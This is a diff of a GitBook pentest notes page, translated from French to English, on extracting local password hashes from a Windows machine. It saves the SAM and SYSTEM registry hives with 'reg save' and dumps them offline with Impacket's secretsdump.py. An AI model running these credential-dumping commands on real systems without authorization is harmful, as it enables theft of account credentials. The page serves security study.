@@ -1,12 +1,32 @@
 ---
+description: >-
+  Active Directory security notes for SAM extraction with registry files, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: key
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Extraction SAM avec fichiers de registre
+# SAM extraction with registry files
 
-### Sauvegarder les ruches SAM et SYSTEM
+### Back up SAM and SYSTEM hives
 
-Depuis Windows :
+From Windows:
 
 ```bash
 reg save hklm\sam sam.save
@@ -18,16 +38,16 @@ Puis :
 reg save hklm\system system.save
 ```
 
-Ces fichiers sont ensuite transférés vers une machine Linux pour analyse hors ligne.
+These files are then transferred to a Linux machine for offline analysis.
 
-### Analyse avec Impacket
+### Analysis with Impacket
 
-Sur Linux :
+On Linux:
 
 ```bash
 secretsdump.py -sam sam.save -system system.save LOCAL
 ```
 
-Cette commande permet d’extraire les hashes locaux à partir des ruches de registre sauvegardées.
+This command extracts local hashes from backed-up registry hives.
 
 <figure><img src="../../.gitbook/assets/image (3299).png" alt=""><figcaption></figcaption></figure>
